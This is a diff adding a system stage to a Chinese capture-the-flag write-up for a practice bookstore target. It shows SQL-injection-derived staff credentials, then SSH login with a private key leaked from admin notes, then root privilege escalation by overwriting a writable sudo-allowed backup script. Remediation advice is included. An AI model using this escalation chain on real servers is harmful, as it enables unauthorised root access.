@@ -1,4 +1,4 @@
-# 山外书房目录检索 — Writeup
+# Northgate Books — Writeup（全链）
 
 自主训练靶机（Node.js + PostgreSQL），考察 UNION SELECT 注入在
 PostgreSQL 严格类型系统下的打法。以下从全新靶机初始状态出发，
@@ -114,11 +114,40 @@ FROM staff_migration_accounts--
 拿到店员用户名与以 `tmp-` 开头的临时口令后，用正常登录接口
 （页面登录或 `POST /api/login`）以店员身份登录，再访问店员
 后台 `/admin`（或 `GET /api/admin/overview`），店内备忘
-`admin_notes` 中有供应商结算复核码，即第二枚 Flag，提交
-「供应商结算复核码」一题。
+`admin_notes` 中有供应商结算复核码，即 User Flag。
 
 注意：普通会员账号访问后台接口会被 403 拒绝，必须用注入读到的
 店员凭据建立真实店员会话。
+
+## 系统阶段：SSH 登录与 sudo 提权（Root Flag）
+
+店员备忘中还有一条「运维 SSH 私钥（ops）」：门店服务器运维账号
+`bookstore`，SSH 端口 2222，仅公钥认证。把备忘中的私钥保存为
+文件并收紧权限后即可登录：
+
+```sh
+chmod 600 ops_id_ed25519
+ssh -i ops_id_ed25519 -p 2222 bookstore@<target>
+```
+
+登录后先看当前账号的 sudo 权限：
+
+```sh
+sudo -l
+# (root) NOPASSWD: /opt/bookstore/scripts/backup.sh
+```
+
+误配置在于：被允许以 root 免密执行的备份脚本
+`/opt/bookstore/scripts/backup.sh` 属主是 `bookstore` 且可写，
+执行内容由低权限账号决定。改写脚本再经 sudo 执行即可提权：
+
+```sh
+printf '#!/bin/sh\ncat /root/root.txt\n' > /opt/bookstore/scripts/backup.sh
+chmod +x /opt/bookstore/scripts/backup.sh
+sudo /opt/bookstore/scripts/backup.sh
+```
+
+输出即 Root Flag。
 
 ## 修复建议
 
@@ -132,6 +161,9 @@ FROM staff_migration_accounts--
   统一返回通用错误并在服务端记录日志，避免给枚举提供反馈。
 - **纵深防御**：对搜索输入做长度与字符集校验只是辅助，
   不能替代参数化；同时审计其他拼接 SQL 的遗留接口。
+- **私钥与 sudo 治理**：运维私钥不得存放在业务备忘中，应使用
+  密钥管理服务并定期轮换；sudo 授权的脚本必须 root 属主且低权限
+  账号不可写，授权范围最小化并审计。
 
 ## 公开参考
 
